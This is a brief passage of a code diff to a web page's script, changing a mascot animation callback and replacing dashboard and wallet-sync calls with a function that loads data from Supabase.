+            document.getElementById("devilMascot").setAttribute("data-pose", String(currentPoseIndex));
         }, 1600);
 
-        updateDashboardUI();
-        syncWalletToSupabase();
+        hydrateFromSupabase();
     });
 </script>
 </body>
